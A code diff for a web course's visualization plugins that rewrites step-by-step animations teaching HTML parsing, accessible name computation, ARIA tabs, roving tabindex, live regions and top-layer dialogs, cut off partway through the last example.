-                    stage: rowHTML("Step 3: CSS Block Box", [{ t: ".lead .tooltip-box { position: absolute; display: block }", c: "is-done" }]),
-                    note: "Step 3: CSS freely turns <code>span.tooltip-box</code> into an absolutely positioned block box after parsing!",
-                },
-                {
-                    stage: rowHTML("Verified", [{ t: "0 hydration errors", c: "is-done" }, { t: ".lead .tooltip-box matches", c: "is-done" }, { t: "aria-describedby wired", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Keep phrasing tags inside <code>&lt;p&gt;</code> (or switch outer wrapper to <code>&lt;div class=\"lead\"&gt;</code>) and let CSS control box display.",
-                },
+                f("main", "Fixed source HTML", [t("<p class='lead'> Hover", "is-act"), t("  <span class='trigger' tabindex='0'> SLA", "is-act"), t("    <span role='tooltip'>…</span>", "is-act"), t("  </span> for details. </p>", "is-act")], "The only change: the tooltip box is now a <code>&lt;span&gt;</code> instead of a <code>&lt;div&gt;</code>."),
+                f("main, p", dom, [t("<p class='lead'> \"Hover \"", "is-act")], "The parser opens <code>p.lead</code> and adds <code>Hover</code>."),
+                f("main, p, span", dom, [lead, t("  <span class='trigger'> \"SLA\"", "is-act")], "It opens <code>span.trigger</code> and adds <code>SLA</code>."),
+                f("main, p, span, span", dom, [lead, trig, t("    <span id='sla-tip' role='tooltip'>", "is-act")], "A <code>&lt;span&gt;</code> is phrasing content, so it is allowed here. Nothing is closed early."),
+                f("main", dom, [lead, trig, tip, t("  \"for details.\"", "is-done")], "All end tags match their start tags. There is one intact paragraph and no extra empty one."),
+                f("main", "CSS after parsing", [t(".lead .tooltip-box matches 1 element", "is-done"), t("position: absolute; display: none", "is-act")], "The selector now matches. CSS may turn the span into a positioned box; it is hidden until needed."),
+                f("main", "Show it", [t(".trigger:hover -> display: block", "is-done"), t(".trigger:focus-visible -> display: block", "is-done")], "The tooltip appears on mouse hover, and also on keyboard focus because the trigger has <code>tabindex=\"0\"</code>."),
+                f("main", "Screen reader", [t("aria-describedby='sla-tip'", "is-done"), t("\"SLA, 99.99% uptime\"", "is-done")], "<code>aria-describedby</code> links the trigger to the tooltip text, so it is announced."),
+                f("main", "Rule", [t("phrasing inside <p>", "is-done"), t("need blocks? use <div class='lead'>", "is-act")], "<b>Conclusion.</b> Inside <code>&lt;p&gt;</code> use only phrasing tags and style them with CSS. If you need real blocks, make the wrapper a <code>&lt;div&gt;</code>."),
             ]);
         },
     };
@@ -2206,28 +2155,30 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         title: "W3C Accessible Name Computation Priority Ladder",
         legend: [["lg-done", "winning name source"], ["lg-cmp", "overridden lower priority"], ["lg-act", "evaluating step"]],
         build() {
-            const ladder = ["1. aria-labelledby", "2. aria-label", "3. <label for> / alt", "4. Inner text (+ ::before)", "5. title fallback"];
+            const ladder = ["aria-labelledby", "aria-label", "<label for>", "inner text", "title"];
+            const f = (win, gone, name, note) => {
+                const marks = {}, tags = {};
+                ladder.forEach((_, i) => {
+                    if (i < gone) { marks[i] = "is-out"; tags[i] = "removed"; }
+                    else if (i === win) { marks[i] = "is-done"; tags[i] = "wins"; }
+                    else if (win >= 0) { marks[i] = "is-dim"; tags[i] = "ignored"; }
+                });
+                return {
+                    stage: stackHTML(namedRow("Sources", ladder, marks, tags), flagRow("Computed name", [{ t: name, c: win >= 0 ? "is-done" : "is-act" }])),
+                    note,
+                };
+            };
             return trace([
-                {
-                    stage: cellsHTML(ladder, { 0: "is-active" }, { 0: "HIGHEST" }),
-                    note: "Priority 1 (<code>aria-labelledby=\"hdr action\"</code>): Concatenates referenced IDs' text — overrides <code>aria-label</code> and inner text (even if referenced nodes are <code>hidden</code>!).",
-                },
-                {
-                    stage: cellsHTML(ladder, { 0: "is-dim", 1: "is-active" }, { 1: "overrides text" }),
-                    note: "Priority 2 (<code>aria-label=\"Close modal\"</code>): Invisible string override — useful for icon-only buttons like <code>&times;</code>.",
-                },
-                {
-                    stage: cellsHTML(ladder, { 0: "is-dim", 1: "is-dim", 2: "is-done" }, { 2: "HTML native" }),
-                    note: "Priority 3 (<code>&lt;label for&gt;</code> / <code>alt</code> / <code>&lt;legend&gt;</code> / <code>&lt;caption&gt;</code>): Visible native HTML association — preferred by First Rule of ARIA!",
-                },
-                {
-                    stage: cellsHTML(ladder, { 0: "is-dim", 1: "is-dim", 2: "is-dim", 3: "is-active", 4: "is-cmp" }, { 3: "incl. CSS content!" }),
-                    note: "Priority 4–5: Element inner text (including CSS <code>::before</code>/<code>::after</code> <code>content</code> glyphs!), with <code>title</code> as fragile last resort.",
-                },
-                {
-                    stage: rowHTML("WCAG 2.5.3 Rule", [{ t: "Start aria-label with visible button text ('Buy' -> 'Buy Enterprise') so Voice Control works!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Prefer visible native labels/text first, use <code>aria-labelledby</code> to join existing context, and preserve visible words inside <code>aria-label</code>.",
-                },
+                f(-1, 0, "not computed yet", "A button has five possible name sources. The accessibility tree gives each element a role, a name, a state and a value. The browser checks sources from left to right and takes the first that exists."),
+                f(0, 0, "\"Billing Close\"", "<code>aria-labelledby=\"hdr action\"</code> is first. It joins the text of the two referenced elements and beats everything else, even if those elements are hidden."),
+                f(1, 1, "\"Close modal\"", "Remove it, and <code>aria-label=\"Close modal\"</code> wins. It is an invisible string that replaces the visible content."),
+                f(2, 2, "\"Close billing panel\"", "Next is the native HTML link: <code>&lt;label for&gt;</code> here (<code>alt</code>, <code>&lt;legend&gt;</code> or <code>&lt;caption&gt;</code> for other elements)."),
+                f(3, 3, "\"×\"", "Then the element's own text, including CSS <code>::before</code> and <code>::after</code> content. A bare <code>×</code> is a poor name."),
+                f(4, 4, "\"Dismiss\"", "With no text at all, <code>title=\"Dismiss\"</code> is the last fallback. It is weak: touch users never see it."),
+                { stage: stackHTML(namedRow("Sources", ladder, { 0: "is-out", 1: "is-out", 2: "is-out", 3: "is-out", 4: "is-out" }), flagRow("Computed name", [{ t: "\"\" (empty)", c: "is-out" }])), note: "With no source at all the name is empty and a screen reader only says <code>button</code>. Every control needs a name." },
+                { stage: flagRow("Voice control", [{ t: "visible: Buy" }, { t: "aria-label: Purchase plan", c: "is-out" }, { t: "say \"Click Buy\" fails", c: "is-out" }]), note: "A voice user says what they see. If the name does not contain the visible word <code>Buy</code>, the command fails (WCAG <code>2.5.3</code>)." },
+                { stage: flagRow("Voice control", [{ t: "visible: Buy" }, { t: "name: Buy Enterprise Plan", c: "is-done" }, { t: "say \"Click Buy\" works", c: "is-done" }]), note: "Start the name with the visible text and add context after it." },
+                { stage: flagRow("Order of choice", [{ t: "1. native text and labels", c: "is-done" }, { t: "2. aria-labelledby", c: "is-done" }, { t: "3. aria-label", c: "is-cmp" }]), note: "<b>Conclusion.</b> Priority is <code>aria-labelledby</code>, <code>aria-label</code>, native label, content, <code>title</code>. Prefer visible native text, and keep those words in any ARIA name." },
             ]);
         },
     };
@@ -2240,43 +2191,36 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "broken", label: "Baseline: Unnamed Icon + aria-hidden Trap + Late Live Div" },
         ],
         build(opt = "fixed") {
+            const f = (marks, label, items, note) => ({
+                stage: stackHTML(
+                    namedRow("Parts", ["close button", "closed drawer", "toast"], marks),
+                    flagRow(label, items)
+                ),
+                note,
+            });
+            const on = (i, c = "is-active") => ({ [i]: c });
             if (opt === "broken") {
                 return trace([
-                    {
-                        stage: rowHTML("Bug 1: <button><svg>...</svg></button>", [{ t: "Accessible Name = '' -> Screen reader just says 'button'!", c: "is-out" }]),
-                        note: "Failure 1 (ARIA Rule 5): Icon-only button has zero text or label, leaving blind users guessing what pressing it does.",
-                    },
-                    {
-                        stage: rowHTML("Bug 2: <aside aria-hidden='true' style='opacity:0'>", [{ t: "Inner <a href> stays in Tab order while silenced in VoiceOver!", c: "is-out" }]),
-                        note: "Failure 2 (ARIA Rule 4): Never put <code>aria-hidden=\"true\"</code> on a container holding focusable controls — keyboard <code>Tab</code> falls into a silent black hole!",
-                    },
-                    {
-                        stage: rowHTML("Bug 3: Late-Mounted <div aria-live='polite'>Saved</div>", [{ t: "Container & text inserted together -> NVDA/JAWS misses announcement!", c: "is-out" }]),
-                        note: "Failure 3: Screen readers only watch <b>mutations inside already-registered</b> live regions.",
-                    },
-                    {
-                        stage: rowHTML("audit", [{ t: "3 critical assistive-technology blockers in one notification drawer", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Hiding pixels with <code>opacity: 0</code> + <code>aria-hidden</code> without disabling focus breaks keyboard navigation.",
-                    },
+                    f({}, "audit", [{ t: "3 parts of a notification drawer" }], "A notification drawer has an icon-only close button, a collapsible panel with a link, and a <code>Saved</code> toast. We test each with keyboard and screen reader."),
+                    f(on(0), "button", [{ t: "<button><svg>…</svg></button>", c: "is-act" }], "The button contains only an icon. There is no text and no label."),
+                    f(on(0, "is-out"), "heard", [{ t: "name = \"\"", c: "is-out" }, { t: "\"button\"", c: "is-out" }], "A screen reader just says <code>button</code>. A blind user cannot know that it closes the drawer."),
+                    f({ 0: "is-out", 1: "is-active" }, "drawer", [{ t: "opacity: 0", c: "is-act" }, { t: "aria-hidden='true'", c: "is-act" }], "The closed drawer is made transparent and hidden from screen readers."),
+                    f({ 0: "is-out", 1: "is-out" }, "Tab", [{ t: "focus enters the invisible link", c: "is-out" }, { t: "nothing is announced", c: "is-out" }], "The link inside can still get focus. Keyboard focus disappears into something that cannot be seen or heard (ARIA rule 4)."),
+                    f({ 0: "is-out", 1: "is-out", 2: "is-active" }, "toast", [{ t: "insert <div aria-live='polite'>Saved</div>", c: "is-act" }], "After saving, the script creates a new live region with the text already inside."),
+                    f({ 0: "is-out", 1: "is-out", 2: "is-out" }, "heard", [{ t: "often nothing", c: "is-out" }], "Screen readers watch for changes inside regions that already exist. A region that appears together with its text is often missed."),
+                    f({ 0: "is-out", 1: "is-out", 2: "is-out" }, "verdict", [{ t: "3 failures", c: "is-out" }], "<b>Conclusion.</b> Visual tricks are not enough: unnamed icons, <code>aria-hidden</code> on focusable content and late live regions each block real users."),
                 ]);
             }
             return trace([
-                {
-                    stage: rowHTML("Fix 1: Named Icon Button", [{ t: "<button aria-label='Close notifications'><svg aria-hidden='true'>", c: "is-done" }]),
-                    note: "Step 1: Name the <code>&lt;button&gt;</code> explicitly and mark the purely decorative <code>&lt;svg aria-hidden=\"true\"&gt;</code>.",
-                },
-                {
-                    stage: rowHTML("Fix 2: Native inert Attribute", [{ t: "<aside class='drawer-closed' inert> -> removes Tab, Clicks & A11y together!", c: "is-done" }]),
-                    note: "Step 2: HTML <code>inert</code> atomically disables keyboard focus, pointer hit-testing, and Accessibility Tree exposure while closed!",
-                },
-                {
-                    stage: rowHTML("Fix 3: Pre-Mounted Live Region", [{ t: "<div id='toast-region' role='status' aria-live='polite'></div> on load", c: "is-done" }]),
-                    note: "Step 3: Keep an empty <code>role=\"status\"</code> container mounted from page load and update its <code>textContent</code> when events complete.",
-                },
-                {
-                    stage: rowHTML("Verified", [{ t: "Clear button name", c: "is-done" }, { t: "0 ghost Tab stops", c: "is-done" }, { t: "100% toast speech", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Explicit icon labels, <code>inert</code> off-canvas state, and persistent <code>role=\"status\"</code> containers satisfy WCAG AA cleanly.",
-                },
+                f({ 0: "is-out", 1: "is-out", 2: "is-out" }, "start", [{ t: "3 failures to fix", c: "is-out" }], "The drawer has an unnamed button, a focusable hidden panel and a silent toast. We fix them one at a time."),
+                f({ 0: "is-active", 1: "is-out", 2: "is-out" }, "fix 1", [{ t: "aria-label='Close notifications'", c: "is-act" }], "Give the <code>&lt;button&gt;</code> a name with <code>aria-label</code>."),
+                f({ 0: "is-done", 1: "is-out", 2: "is-out" }, "icon", [{ t: "<svg aria-hidden='true' focusable='false'>", c: "is-done" }, { t: "\"Close notifications, button\"", c: "is-done" }], "Hide the decorative SVG from the tree. The screen reader now says the name and the role."),
+                f({ 0: "is-done", 1: "is-active", 2: "is-out" }, "fix 2", [{ t: "<aside class='drawer-closed' inert>", c: "is-act" }], "Put <code>inert</code> on the closed drawer and remove the hand-written <code>aria-hidden</code>."),
+                f({ 0: "is-done", 1: "is-done", 2: "is-out" }, "Tab", [{ t: "no focus", c: "is-done" }, { t: "no clicks", c: "is-done" }, { t: "not in a11y tree", c: "is-done" }], "<code>inert</code> removes the whole subtree from Tab order, clicks and the accessibility tree at once."),
+                f({ 0: "is-done", 1: "is-done", 2: "is-active" }, "fix 3", [{ t: "<div role='status' aria-live='polite'></div>", c: "is-act" }, { t: "present from page load" }], "Keep one empty live region in the page from the start, so the screen reader registers it."),
+                f({ 0: "is-done", 1: "is-done", 2: "is-active" }, "save", [{ t: "region.textContent = 'Settings saved'", c: "is-act" }], "When saving finishes, only the text inside the existing region changes."),
+                f({ 0: "is-done", 1: "is-done", 2: "is-done" }, "heard", [{ t: "\"Settings saved\"", c: "is-done" }, { t: "after current speech", c: "is-cmp" }], "The change is announced politely: it waits for the current sentence and does not move focus."),
+                f({ 0: "is-done", 1: "is-done", 2: "is-done" }, "rule", [{ t: "name it", c: "is-done" }, { t: "inert it", c: "is-done" }, { t: "pre-mount it", c: "is-done" }], "<b>Conclusion.</b> Name icon buttons, make closed panels <code>inert</code>, and write toast text into a live region that already exists."),
             ]);
         },
     };
@@ -2286,35 +2230,29 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         legend: [["lg-done", "tabindex='0' (active Tab stop)"], ["lg-cmp", "tabindex='-1' (Arrow-focusable)"], ["lg-act", "keypress"]],
         build() {
             const tabs = ["Overview", "Metrics", "Logs", "Alerts"];
+            const f = (zero, focus, key, what, note) => {
+                const marks = {}, tags = {};
+                tabs.forEach((_, i) => {
+                    marks[i] = i === focus ? "is-active" : i === zero ? "is-done" : "is-cmp";
+                    tags[i] = zero < 0 ? "0" : i === zero ? "tabindex=0" : "-1";
+                });
+                return {
+                    stage: stackHTML(namedRow("Tabs", tabs, marks, tags), rowHTML(key, [{ t: what, c: "is-act" }])),
+                    note,
+                };
+            };
             return trace([
-                {
-                    stage: stackHTML(
-                        cellsHTML(tabs, { 0: "is-done", 1: "is-dim", 2: "is-dim", 3: "is-dim" }, { 0: "tabindex=0", 1: "-1", 2: "-1", 3: "-1" }),
-                        rowHTML("Key: Tab", [{ t: "Enters tablist at 'Overview' (1 single Tab stop for whole group!)", c: "is-act" }])
-                    ),
-                    note: "Initial state: Only <code>Overview</code> has <code>tabindex=\"0\"</code>; siblings carry <code>tabindex=\"-1\"</code> so pressing <code>Tab</code> again jumps straight into the panel!",
-                },
-                {
-                    stage: stackHTML(
-                        cellsHTML(tabs, { 0: "is-dim", 1: "is-done", 2: "is-dim", 3: "is-dim" }, { 0: "-1", 1: "tabindex=0", 2: "-1", 3: "-1" }),
-                        rowHTML("Key: ArrowRight", [{ t: "Moves tabindex='0' + .focus() to 'Metrics' (idx 0 -> 1)", c: "is-act" }])
-                    ),
-                    note: "Pressing <code>ArrowRight</code> shifts <code>tabindex=\"0\"</code> to <code>Metrics</code>, sets <code>Overview</code> to <code>-1</code>, and calls <code>metricsTab.focus()</code>.",
-                },
-                {
-                    stage: stackHTML(
-                        cellsHTML(tabs, { 0: "is-dim", 1: "is-dim", 2: "is-dim", 3: "is-done" }, { 0: "-1", 1: "-1", 2: "-1", 3: "tabindex=0" }),
-                        rowHTML("Key: End", [{ t: "Jumps directly to last item 'Alerts' (idx 3)", c: "is-act" }])
-                    ),
-                    note: "Pressing <code>End</code> jumps straight to index <code>3</code> (<code>Alerts</code>); pressing <code>ArrowRight</code> once more wraps modulo <code>4</code> back to <code>0</code>!",
-                },
-                {
-                    stage: stackHTML(
-                        cellsHTML(tabs, { 0: "is-done", 1: "is-dim", 2: "is-dim", 3: "is-dim" }, { 0: "wrapped -> 0", 1: "-1", 2: "-1", 3: "-1" }),
-                        rowHTML("Key: Tab (Exit)", [{ t: "Leaves tablist in 1 keystroke; Shift+Tab returns to last active tab!", c: "is-done" }])
-                    ),
-                    note: "<b>Conclusion.</b> Roving <code>tabindex</code> turns N-button toolbars and tablists into <code>1</code> fast <code>Tab</code> stop with smooth wrap-around arrow navigation.",
-                },
+                f(-1, -1, "Problem", "4 buttons = 4 Tab stops", "A tablist has four native buttons. Each is in the Tab order, so a keyboard user presses <code>Tab</code> four times to get past the group."),
+                f(0, -1, "Setup", "one item 0, the rest -1", "Roving <code>tabindex</code>: the active tab gets <code>tabindex=\"0\"</code>, the other three get <code>-1</code>."),
+                f(0, 0, "Tab", "enter the group", "<code>Tab</code> enters the group and lands on <code>Overview</code>, the only item in the Tab order."),
+                f(1, 1, "ArrowRight", "index 0 -> 1", "The script gives <code>Metrics</code> <code>tabindex=\"0\"</code>, sets <code>Overview</code> to <code>-1</code> and calls <code>focus()</code> on <code>Metrics</code>."),
+                f(2, 2, "ArrowRight", "index 1 -> 2", "Again: the <code>0</code> and the focus move together to <code>Logs</code>."),
+                f(3, 3, "End", "jump to index 3", "<code>End</code> jumps to the last tab, <code>Alerts</code>. <code>Home</code> would jump to the first."),
+                f(0, 0, "ArrowRight", "(3 + 1) % 4 = 0", "At the end, <code>ArrowRight</code> wraps to the start using the remainder <code>% 4</code>."),
+                f(3, 3, "ArrowLeft", "(0 - 1 + 4) % 4 = 3", "<code>ArrowLeft</code> wraps the other way. Adding <code>4</code> keeps the number positive."),
+                f(3, -1, "Tab", "leave the group", "One <code>Tab</code> leaves the whole group, because the other three tabs are <code>-1</code>."),
+                f(3, 3, "Shift+Tab", "back to Alerts", "<code>Shift+Tab</code> returns to <code>Alerts</code>: it still holds <code>tabindex=\"0\"</code>, so the group remembers its place."),
+                f(3, -1, "Rule", "1 Tab stop + arrow keys", "<b>Conclusion.</b> In a composite widget keep exactly one item at <code>tabindex=\"0\"</code> and move it with the arrow keys, <code>Home</code> and <code>End</code>."),
             ]);
         },
     };
@@ -2327,43 +2265,44 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "naive", label: "Baseline: 3 Plain <button> Elements" },
         ],
         build(opt = "roving") {
+            const items = ["Overview", "Metrics", "Logs", "panel link"];
+            const f = (marks, tags, key, what, c, note) => ({
+                stage: stackHTML(namedRow("Buttons", items, marks, tags), flagRow(key, [{ t: what, c }])),
+                note,
+            });
             if (opt === "naive") {
+                const at = (i) => ({ [i]: "is-active" });
                 return trace([
-                    {
-                        stage: cellsHTML(["[Overview]", "[Metrics]", "[Logs]", "[Panel Content Link]"], { 0: "is-active" }, { 0: "Tab #1" }),
-                        note: "Tab #1 lands on <code>Overview</code>, announced only as generic <em>\"Overview, button\"</em> (missing <em>\"tab, 1 of 3, selected\"</em>).",
-                    },
-                    {
-                        stage: cellsHTML(["[Overview]", "[Metrics]", "[Logs]", "[Panel Content Link]"], { 1: "is-out", 2: "is-out" }, { 1: "Tab #2", 2: "Tab #3" }),
-                        note: "User must press <code>Tab</code> through every inactive tab button just to reach the active panel's content! (In a 12-button toolbar = 12 presses!)",
-                    },
-                    {
-                        stage: rowHTML("ArrowRight Pressed", [{ t: "Nothing happens — plain buttons ignore ArrowLeft / ArrowRight!", c: "is-out" }]),
-                        note: "Expecting standard desktop/APG arrow-key switching fails completely.",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Missing role='tablist', aria-selected, aria-controls, and roving tabindex", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Composite widgets require WAI-ARIA roles plus roving <code>tabindex</code> keyboard management.",
-                    },
+                    f({}, {}, "setup", "3 plain <button> elements", "is-act", "Three plain buttons act as tabs, followed by the content of the open panel, which holds a link."),
+                    f(at(0), { 0: "Tab 1" }, "Tab", "heard: \"Overview, button\"", "is-act", "<code>Tab</code> lands on <code>Overview</code>. It is announced as a plain button, not as a selected tab."),
+                    f(at(1), { 1: "Tab 2" }, "Tab", "inactive button", "is-out", "The next <code>Tab</code> goes to <code>Metrics</code>, an inactive button."),
+                    f(at(2), { 2: "Tab 3" }, "Tab", "inactive button", "is-out", "Another <code>Tab</code> for <code>Logs</code>."),
+                    f(at(3), { 3: "Tab 4" }, "Tab", "panel content reached", "is-cmp", "Only the fourth press reaches the panel. With <code>12</code> buttons it would take <code>13</code>."),
+                    f(at(0), { 0: "focus" }, "ArrowRight", "nothing happens", "is-out", "Back on <code>Overview</code>, pressing <code>ArrowRight</code> does nothing. Plain buttons have no arrow-key behaviour."),
+                    f(at(1), { 1: "clicked" }, "Enter on Metrics", "selection is only visual", "is-out", "Activating <code>Metrics</code> can swap the panel, but without <code>aria-selected</code> a screen reader is not told which tab is open."),
+                    f({ 0: "is-out", 1: "is-out", 2: "is-out" }, {}, "missing", "role=tablist / tab / tabpanel, aria-selected, aria-controls", "is-out", "Nothing says these buttons belong together or which panel each one controls."),
+                    f({ 0: "is-out", 1: "is-out", 2: "is-out" }, {}, "verdict", "extra Tab stops + no tab meaning", "is-out", "<b>Conclusion.</b> Buttons that look like tabs are not tabs. Add the ARIA tab roles and roving <code>tabindex</code> with arrow keys."),
                 ]);
             }
+            const state = (sel, focus, key, what, note) => {
+                const marks = {}, tags = {};
+                [0, 1, 2].forEach((i) => {
+                    marks[i] = i === focus ? "is-active" : i === sel ? "is-done" : "is-dim";
+                    tags[i] = i === sel ? "0, selected" : "-1";
+                });
+                if (focus === 3) marks[3] = "is-active";
+                return f(marks, tags, key, what, "is-act", note);
+            };
             return trace([
-                {
-                    stage: cellsHTML(["Overview (tab, sel=true, ti=0)", "Metrics (ti=-1)", "Logs (ti=-1)"], { 0: "is-done", 1: "is-dim", 2: "is-dim" }),
-                    note: "Step 1: <code>role=\"tablist\"</code> wraps <code>role=\"tab\"</code> buttons; only active <code>Overview</code> carries <code>tabindex=\"0\"</code> and <code>aria-selected=\"true\"</code>.",
-                },
-                {
-                    stage: rowHTML("Press Tab Once More", [{ t: "Skips inactive tabs -> lands directly on #panel-overview (role='tabpanel')!", c: "is-done" }]),
-                    note: "Step 2: Pressing <code>Tab</code> bypasses inactive tabs straight into the active <code>tabpanel</code> in a single keystroke!",
-                },
-                {
-                    stage: cellsHTML(["Overview (ti=-1)", "Metrics (tab, sel=true, ti=0)", "Logs (ti=-1)"], { 0: "is-dim", 1: "is-done", 2: "is-dim" }),
-                    note: "Step 3: Inside the tablist, <code>ArrowRight</code> activates <code>Metrics</code>, updates <code>aria-selected</code>, swaps <code>hidden</code> panels, and roves <code>tabindex=\"0\"</code>.",
-                },
-                {
-                    stage: rowHTML("Shift + Tab Memory", [{ t: "Returning from panel via Shift+Tab lands right back on 'Metrics'!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Roving <code>tabindex</code> remembers the active tab naturally because only that tab holds <code>tabindex=\"0\"</code>.",
-                },
+                state(0, -1, "setup", "role=tablist > 3 role=tab", "Three tabs sit in a <code>role=\"tablist\"</code>. Only <code>Overview</code> has <code>tabindex=\"0\"</code> and <code>aria-selected=\"true\"</code>; its panel is visible."),
+                state(0, 0, "Tab", "heard: \"Overview, tab, selected, 1 of 3\"", "<code>Tab</code> enters the list on the selected tab, and the role and position are announced."),
+                state(1, 1, "ArrowRight", "next = (0 + 1) % 3 = 1", "Focus moves to <code>Metrics</code>. It gets <code>tabindex=\"0\"</code> and <code>aria-selected=\"true\"</code>; <code>Overview</code> gets <code>-1</code> and <code>false</code>."),
+                state(1, 1, "panels", "#panel-metrics shown, others hidden", "In the same update the Metrics panel loses <code>hidden</code> and the Overview panel gains it."),
+                state(1, 3, "Tab", "skip Logs, go into the panel", "<code>Tab</code> skips the inactive tab and goes straight into the open panel."),
+                state(1, 1, "Shift+Tab", "back to Metrics", "<code>Shift+Tab</code> returns to <code>Metrics</code>, the only tab in the Tab order."),
+                state(2, 2, "End", "jump to Logs", "<code>End</code> selects the last tab, <code>Logs</code>. <code>Home</code> selects the first."),
+                state(0, 0, "ArrowRight", "(2 + 1) % 3 = 0", "<code>ArrowRight</code> on the last tab wraps back to <code>Overview</code>."),
+                state(0, -1, "rule", "1 Tab stop + arrows", "<b>Conclusion.</b> Tab roles give the meaning, and roving <code>tabindex</code> with arrow keys gives one fast <code>Tab</code> stop for the whole group."),
             ]);
         },
     };
@@ -2372,877 +2311,842 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         title: "Browser Top Layer Plane vs Document overflow: hidden & z-index: 999999",
         legend: [["lg-out", "trapped in document tree"], ["lg-done", "Top Layer (above everything!)"], ["lg-act", "promoting"]],
         build() {
+            const doc = (title, boxes, H = 196) => layoutStageSVG(760, H, title, boxes);
+            const b = (x, y, w, label, state) => ({ x, y, w, h: 30, label, state });
+            const base = (tag = "") => [b(40, 38, 680, `header (z-index: 999999)${tag}`, tag ? "n-idle" : "n-cmp"), b(40, 78, 250, `card${tag || ": overflow hidden"}`, "n-idle")];
+            const dlg = (st = "n-done") => b(130, 112, 500, "top layer 1: <dialog> + ::backdrop", st);
+            const pop = (st = "n-done") => b(230, 148, 300, "top layer 2: [popover]", st);
             return trace([
-                {
-                    stage: layoutStageSVG(760, 150, "Document Stacking Tree (Sticky Header z-index: 999999 + Card overflow: hidden)", [
-                        { x: 40, y: 28, w: 680, h: 34, label: "header (z-index: 999999)", state: "n-cmp" },
-                        { x: 40, y: 74, w: 420, h: 56, label: "div.card (overflow: hidden; transform: scale(1))", state: "n-idle" },
-                    ]),
-                    note: "Initial scene: A nested trigger sits inside a card with both <code>overflow: hidden</code> and <code>transform: scale(1)</code>, beneath a <code>z-index: 999999</code> header.",
-                },
-                {
-                    stage: rowHTML("1. dialog.showModal()", [{ t: "Promoted to Top Layer [0] + renders ::backdrop + marks document inert!", c: "is-act" }]),
-                    note: "Step 1: Calling <code>dialog.showModal()</code> lifts <code>&lt;dialog&gt;</code> out of document stacking into the browser's dedicated <b>Top Layer</b> plane!",
-                },
-                {
-                    stage: rowHTML("2. Open Help [popover]", [{ t: "Promoted to Top Layer [1] -> stacks cleanly ABOVE open dialog AND z-index:999999!", c: "is-act" }]),
-                    note: "Step 2: Opening a <code>popover=\"auto\"</code> inside the dialog promotes it to Top Layer slot <code>[1]</code> (last promoted paints on top!).",
-                },
-                {
-                    stage: layoutStageSVG(760, 156, "Top Layer Renders Above Entire Document Tree & Ignores Ancestor Clipping!", [
-                        { x: 40, y: 28, w: 680, h: 32, label: "Document Tree (inert behind ::backdrop)", state: "n-idle" },
-                        { x: 140, y: 68, w: 480, h: 42, label: "Top Layer [0]: <dialog open> + ::backdrop", state: "n-done" },
-                        { x: 260, y: 114, w: 280, h: 30, label: "Top Layer [1]: [popover]:popover-open", state: "n-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> Native <code>&lt;dialog&gt;</code> and <code>[popover]</code> render in the Top Layer, escaping <code>z-index</code> wars and <code>overflow: hidden</code> clipping with zero JS portals.",
-                },
+                { stage: doc("Normal document", base()), note: "A page has a header with <code>z-index: 999999</code> and a card with <code>overflow: hidden</code> and <code>transform</code>. A button in the card opens a dialog." },
+                { stage: doc("A normal popup inside the card", [...base(), b(310, 78, 330, "absolute popup: clipped", "n-out")]), note: "A plain absolutely positioned popup inside the card is cut off by <code>overflow: hidden</code>. A bigger <code>z-index</code> cannot help with clipping." },
+                { stage: doc("dialog.showModal()", [...base(), dlg("n-act")]), note: "<code>dialog.showModal()</code> moves the dialog to the <b>top layer</b>, a plane painted above the whole document. The card can no longer clip it." },
+                { stage: doc("The header does not matter", [...base(), dlg()]), note: "The header's <code>999999</code> is irrelevant: <code>z-index</code> only orders things inside the document, and the top layer is above all of it." },
+                { stage: doc("::backdrop and inert background", [...base(", inert"), dlg()]), note: "A <code>::backdrop</code> covers the page and the rest of the document becomes <code>inert</code>, so Tab and screen readers stay inside the dialog." },
+                { stage: doc("Open a popover inside the dialog", [...base(", inert"), dlg(), pop("n-act")]), note: "A button in the dialog opens a <code>popover=\"auto\"</code> with <code>popovertarget</code>, no JavaScript. It enters the top layer after the dialog, so it paints above it." },
+                { stage: doc("Escape: the last one opened closes first", [...base(", inert"), dlg("n-act"), b(230, 148, 300, "popover: closed", "n-idle")]), note: "<code>Escape</code> closes the popover first. An <code>auto</code> popover also closes on a click outside it. The dialog stays open." },
+                { stage: doc("Escape again", [...base(), b(310, 78, 330, "focus back on opener", "n-done")]), note: "A second <code>Escape</code> fires <code>cancel</code> and then <code>close</code>. The page is interactive again and focus returns to the button that opened the dialog." },
+                { stage: doc("Contrast: dialog.show()", [...base(), b(310, 78, 330, "non-modal dialog: no top layer", "n-cmp")]), note: "<code>dialog.show()</code> is different: no top layer, no backdrop, no <code>inert</code>. The dialog is a normal positioned box and can be clipped." },
+                { stage: doc("Result", [...base(), dlg(), pop()]), note: "<b>Conclusion.</b> <code>showModal()</code> and <code>[popover]</code> use the top layer, so they escape clipping and <code>z-index</code> fights and need no portal library." },
             ]);
         },
     };
 
     VIZ["q20-dialog-top-layer"] = {
         title: "Native <dialog> Modal Lifecycle & Avoiding the display: flex CSS Trap",
-        legend: [["lg-out", "closed dialog stuck visible!"], ["lg-done", "clean Top-Layer modal"]],
+        legend: [["lg-act", "current step"], ["lg-out", "closed dialog stuck visible!"], ["lg-done", "clean Top-Layer modal"]],
         options: [
             { value: "scoped", label: "Optimal: dialog[open] { display: grid } + method='dialog'" },
             { value: "trap", label: "Baseline Bug: Unscoped .confirm-dialog { display: flex }" },
         ],
         build(opt = "scoped") {
+            const screen = (label, page, pageState, dlg, dlgState) =>
+                layoutStageSVG(760, 150, label, [
+                    { x: 40, y: 38, w: 680, h: 36, label: page, state: pageState },
+                    { x: 170, y: 90, w: 420, h: 40, label: dlg, state: dlgState },
+                ]);
+            const step = (stage, chips, note) => ({ stage: stackHTML(stage, flagRow("state", chips)), note });
             if (opt === "trap") {
+                const trigger = "page with [Delete Cluster] button";
                 return trace([
-                    {
